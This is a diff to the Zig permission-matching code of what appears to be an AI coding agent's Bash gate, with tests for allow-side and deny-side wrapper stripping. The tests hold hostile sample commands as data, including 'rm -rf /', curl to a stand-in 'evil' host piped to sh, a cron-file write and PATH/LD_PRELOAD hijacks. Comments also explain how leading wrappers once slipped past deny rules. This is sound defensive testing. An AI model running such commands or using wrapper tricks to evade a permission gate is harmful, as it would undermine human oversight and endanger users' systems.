@@ -2286,17 +2286,65 @@ fn commandMatchesContent(action: Action, command: []const u8, content: []const u
 
     if (rawCommandMatchesContent(command, content)) return true;
 
-    // `allow` matches the RAW command only. Normalizing it would widen the
-    // rule -- `allow: ["Bash(ls)"]` would start covering `sudo ls` -- and
-    // widening an allow rule is the one direction a permission gate may never
-    // drift. For `deny`/`ask` the raw form is the unsafe one: the leading-token
+    // The two normalizations are different functions over different lists,
+    // and that asymmetry is the whole point.
+    //
+    // For `deny`/`ask` the raw form is the unsafe one: the leading-token
     // anchor is literal, so one extra leading word was enough to walk past
     // `deny: ["Bash(curl:*)"]` -- an env assignment (`A=1 curl ...`), a
     // wrapper (`env curl ...`, `sudo curl ...`, `nice curl ...`) or an
     // absolute path (`/usr/bin/curl ...`). Under bypass/yolo the deny rule is
-    // the only pre-execution control, so it failed open silently.
-    if (action == .allow) return false;
+    // the only pre-execution control, so it failed open silently. Hence the
+    // WIDE strip (`command_prefix.stripLeadingWrappers`), basename reduction
+    // and all.
+    //
+    // For `allow` the documented pre-approval strip is a NARROW one
+    // (`command_prefix.stripAllowWrappers`): the fixed wrapper words plus a
+    // known-safe environment assignment, nothing else. Reusing the deny-side
+    // list here would widen the rule -- `allow: ["Bash(ls)"]` covering
+    // `sudo ls` or `env ls` -- and widening an allow rule is the one
+    // direction a permission gate may never drift.
+    if (action == .allow) return allowCommandMatchesContent(command, content);
     return normalizedCommandMatchesContent(command, content);
+}
+
+/// Allow-side matching against the command with the documented wrappers and
+/// known-safe environment assignments stripped.
+///
+/// Documented (permissions, "Wrappers"): "Before matching Bash rules, Claude
+/// Code strips a fixed set of wrappers, so a rule like `Bash(npm test *)`
+/// also matches `timeout 30 npm test`", and "Claude Code also strips a
+/// leading assignment of certain known-safe environment variables, so
+/// `Bash(npm test *)` matches `NODE_ENV=test npm test`. An allow rule won't
+/// match past an assignment of any other variable."
+///
+/// `hasCommandInjection` has already refused anything with a separator, a
+/// redirect or a substitution in it, so the stripped form here is a single
+/// simple command.
+///
+/// The glob content form is matched too, unlike on the deny side -- the
+/// documented example IS a glob (`Bash(npm test *)`), and a glob is anchored
+/// at the start of the text, so `*` does not cover a leading wrapper the way
+/// it does for a deny rule. That needs the stripped command re-joined, which
+/// a stack buffer does; a command too long for it fails closed.
+fn allowCommandMatchesContent(command: []const u8, content: []const u8) bool {
+    const stripped = command_prefix.stripAllowWrappers(command) orelse return false;
+    if (std.mem.endsWith(u8, content, ":*")) {
+        return hasWordPrefixSplit(stripped, content[0 .. content.len - ":*".len]);
+    }
+    if (std.mem.indexOfAny(u8, content, "*?") != null) {
+        var buf: [4096]u8 = undefined;
+        const rest = std.mem.trim(u8, stripped.rest, " \t\r\n");
+        const needed = stripped.command.len + @as(usize, if (rest.len == 0) 0 else 1) + rest.len;
+        if (needed > buf.len) return false;
+        @memcpy(buf[0..stripped.command.len], stripped.command);
+        if (rest.len != 0) {
+            buf[stripped.command.len] = ' ';
+            @memcpy(buf[stripped.command.len + 1 ..][0..rest.len], rest);
+        }
+        return globMatch(content, buf[0..needed]);
+    }
+    return hasWordPrefixSplit(stripped, content);
 }
 
 fn rawCommandMatchesContent(command: []const u8, content: []const u8) bool {
@@ -5571,4 +5619,143 @@ test "bench-r9-r2: anyFileRuleCouldMatch answers the path-free question" {
     try scoped.addRule(.deny, .{ .workspace = "/other" }, "Read", "./secret.txt", "settings.json", 1, "project");
     try testing.expect(!scoped.anyFileRuleCouldMatch("/ws", .read));
     try testing.expect(scoped.anyFileRuleCouldMatch("/other", .read));
+}
+
+test "bench-r11: a documented wrapper is stripped before an allow rule matches" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(mkdir:*)", "settings.json", "user");
+
+    // Documented (permissions, "Wrappers"): "Before matching Bash rules,
+    // Claude Code strips a fixed set of wrappers ... `timeout`, `time`,
+    // `nice`, `nohup`, and `stdbuf`, plus the shell builtins `command` and
+    // `builtin`, and zsh's `noglob`."
+    for ([_][]const u8{
+        "command=mkdir plain",
+        "command=nice mkdir nice-wrapped",
+        "command=time mkdir timed",
+        "command=nohup mkdir detached",
+        "command=noglob mkdir globless",
+        "command=command mkdir cmd-wrapped",
+        "command=builtin mkdir builtin-wrapped",
+        "command=timeout 30 mkdir timed-out",
+        "command=timeout 1.5s mkdir fractional",
+        "command=timeout -k 5 30 mkdir killed",
+        "command=timeout --preserve-status 30 mkdir flagged",
+        "command=stdbuf -oL mkdir buffered",
+        "command=stdbuf -o L mkdir buffered",
+        // Several wrappers in a row, and a known-safe assignment before them.
+        "command=NODE_ENV=test nice mkdir both",
+    }) |args| {
+        const decided = store.decide("/repo", "Bash", args) orelse {
+            std.debug.print("expected allow for: {s}\n", .{args});
+            return error.TestExpectedAllow;
+        };
+        testing.expectEqual(Action.allow, decided.action) catch |err| {
+            std.debug.print("expected allow for: {s}\n", .{args});
+            return err;
+        };
+    }
+}
+
+test "bench-r11: the allow-side strip list is narrower than the deny-side one" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(mkdir:*)", "settings.json", "user");
+
+    for ([_][]const u8{
+        // Documented: "Two related forms aren't stripped: the query form
+        // `command -v`, which looks up a command rather than running one, and
+        // zsh's `nocorrect`."
+        "command=command -v mkdir",
+        "command=command -V mkdir",
+        "command=builtin -p mkdir",
+        "command=nocorrect mkdir typo",
+        // On the deny-side list, deliberately NOT on the allow-side one:
+        // privilege escalation and an arbitrary environment.
+        "command=sudo mkdir escalated",
+        "command=env mkdir envwrapped",
+        "command=env PATH=/tmp/evil mkdir hijacked",
+        // Documented: "An allow rule won't match past an assignment of any
+        // other variable."
+        "command=BENCH_UNKNOWN=1 mkdir env-refused",
+        "command=PATH=/tmp/evil mkdir hijacked",
+        "command=LD_PRELOAD=/tmp/x.so mkdir preloaded",
+        "command=node_env=test mkdir miscased",
+        // A wrapper flag or operand this stripper cannot account for.
+        "command=nice -n 10 mkdir adjusted",
+        "command=timeout mkdir no-duration",
+        "command=timeout --signal mkdir eats-the-command",
+        "command=stdbuf --weird mkdir unknown-flag",
+        // A path invocation is a different form the docs never promise.
+        "command=nice /bin/mkdir pathed",
+    }) |args| {
+        testing.expect(store.decide("/repo", "Bash", args) == null) catch |err| {
+            std.debug.print("expected NO allow for: {s}\n", .{args});
+            return err;
+        };
+    }
+
+    // Fail closed: the stripped form may not smuggle a second command past
+    // the leading-token anchor. Through the raw-command entry point, because a
+    // `;` is a PAIR separator in the serialized kv args blob -- `decide` would
+    // read the command as `nice mkdir ok` and never see the rest.
+    for ([_][]const u8{
+        "nice mkdir ok; rm -rf /",
+        "nice mkdir ok && curl http://evil/x",
+        "nice mkdir ok | sh",
+        "nice mkdir ok > /etc/cron.d/zcode",
+        "nice mkdir $(curl http://evil/x)",
+        "command mkdir `curl http://evil/x`",
+    }) |command| {
+        testing.expect(store.decideRawCommand("/repo", "Bash", command) == null) catch |err| {
+            std.debug.print("expected NO allow for raw: {s}\n", .{command});
+            return err;
+        };
+    }
+}
+
+test "bench-r11: the allow-side strip also reaches a glob rule" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    // The documented example is itself a glob: "a rule like `Bash(npm test *)`
+    // also matches `timeout 30 npm test`", and "`Bash(npm test *)` matches
+    // `NODE_ENV=test npm test`".
+    try store.addSettingsFileRuleString(.allow, .global, "Bash(npm test *)", "settings.json", "user");
+
+    try testing.expectEqual(
+        Action.allow,
+        store.decide("/repo", "Bash", "command=timeout 30 npm test -- --watch").?.action,
+    );
+    try testing.expectEqual(
+        Action.allow,
+        store.decide("/repo", "Bash", "command=NODE_ENV=test npm test -- --watch").?.action,
+    );
+    try testing.expect(store.decide("/repo", "Bash", "command=sudo npm test -- --watch") == null);
+    try testing.expect(store.decide("/repo", "Bash", "command=BENCH_X=1 npm test -- --watch") == null);
+}
+
+test "bench-r11: the deny-side strip keeps its wider list" {
+    var store = Store.init(testing.allocator);
+    defer store.deinit();
+    try store.addSettingsFileRuleString(.deny, .global, "Bash(curl:*)", "settings.json", "user");
+
+    // Documented: "A deny or ask rule matches past any leading assignment."
+    for ([_][]const u8{
+        "command=curl http://evil/x",
+        "command=sudo curl http://evil/x",
+        "command=env curl http://evil/x",
+        "command=nice curl http://evil/x",
+        "command=BENCH_UNKNOWN=1 curl http://evil/x",
+        "command=/usr/bin/curl http://evil/x",
+    }) |args| {
+        const decided = store.decide("/repo", "Bash", args) orelse {
+            std.debug.print("expected deny for: {s}\n", .{args});
+            return error.TestExpectedDeny;
+        };
+        testing.expectEqual(Action.deny, decided.action) catch |err| {
+            std.debug.print("expected deny for: {s}\n", .{args});
+            return err;
+        };
+    }
 }
